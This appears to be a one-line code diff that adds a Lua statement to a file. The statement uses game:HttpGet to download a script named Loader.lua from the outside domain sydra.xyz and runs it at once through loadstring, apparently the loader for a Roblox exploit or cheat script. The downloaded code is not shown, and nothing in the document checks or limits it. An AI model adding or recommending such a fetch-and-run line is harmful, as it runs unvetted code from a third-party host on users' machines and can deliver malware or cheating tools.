@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://sydra.xyz/Loader.lua"))()
